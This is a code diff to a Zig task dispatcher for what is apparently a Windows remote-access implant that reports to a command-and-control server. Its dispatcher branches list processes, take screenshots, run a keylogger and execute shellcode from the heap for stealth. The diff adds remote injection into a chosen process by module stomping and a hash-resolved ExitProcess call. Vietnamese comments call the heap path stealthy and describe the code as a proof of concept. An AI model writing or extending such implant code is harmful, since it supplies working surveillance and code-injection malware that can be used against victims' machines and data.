@@ -1,10 +1,14 @@
 const std = @import("std");
-const root = @import("../root.zig");
-const dbg = root.common.dbg;
-const injector = root.core.injector;
-const coff_loader = root.core.coff_loader;
-const crypto = root.storage.crypto;
-const stegano = root.storage.stegano;
+const common = @import("../common.zig");
+const defs = @import("../definitions/definitions.zig");
+const resolver = @import("../api/resolver.zig");
+const processes = @import("processes.zig");
+const spy = @import("spy.zig");
+const injector = @import("injector.zig");
+const coff_loader = @import("coff_loader.zig");
+const crypto = @import("../storage/crypto.zig");
+const stegano = @import("../storage/stegano.zig");
+const dbg = common.dbg;
 
 pub const TaskId = enum(u8) {
     // Agent Control (0x01 - 0x0F)
@@ -54,12 +58,12 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
 
     switch (packet.task_id) {
         .PROC_LIST => {
-            root.core.processes.listProcesses(allocator) catch |err| {
+            processes.listProcesses(allocator) catch |err| {
                 dbg("Process listing failed: {any}", .{err});
             };
         },
         .PEX_SCREENSHOT => {
-            root.core.spy.takeScreenshot() catch |err| {
+            spy.takeScreenshot() catch |err| {
                 dbg("Screen capture failed: {any}", .{err});
             };
         },
@@ -71,13 +75,27 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
                 duration = std.fmt.parseInt(u32, packet.args, 10) catch 30;
             }
             
-            root.core.spy.startKeylogger(allocator, duration) catch |err| {
+            spy.startKeylogger(allocator, duration) catch |err| {
                 dbg("Keylogger failed: {any}", .{err});
             };
         },
         .INJ_SHELLCODE => {
-            // Thực thi shellcode trực tiếp từ tham số
+            // Mặc định dùng Heap execution cho stealth, 
+            // hoặc chuyển sang Module Stomping nếu được yêu cầu (PoC mặc định dùng Heap)
             injector.executeViaHeap(packet.args);
+        },
+        .INJ_REMOTE => {
+            dbg("Processing Remote Injection (Module Stomping)...", .{});
+            // Giả sử 4 byte đầu của args là PID
+            if (packet.args.len >= 4) {
+                const target_pid = std.mem.readInt(u32, packet.args[0..4], .little);
+                const payload = packet.args[4..];
+                injector.moduleStomping(target_pid, payload) catch |err| {
+                    dbg("Module Stomping failed: {any}", .{err});
+                };
+            } else {
+                dbg("Invalid args for Remote Injection.", .{});
+            }
         },
         .INJ_BOF => {
             dbg("Processing BOF Payload...", .{});
@@ -105,8 +123,8 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
         },
         .SYS_DIE => {
             dbg("Termination command received. Unloading...", .{});
-            const pEP: *const fn (u32) callconv(root.common.WINAPI) noreturn = @ptrCast(root.api.resolver.resolveAPI(root.api.resolver.H_KERNEL32, root.api.resolver.additiveHash("ExitProcess")) orelse return);
-            pEP(0);
+            const pExitProcess: *const fn (u32) callconv(common.WINAPI) noreturn = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("ExitProcess")) orelse return);
+            pExitProcess(0);
         },
         .SYS_INFO => {
             // Logic thu thập thông tin và gửi trả lại C2
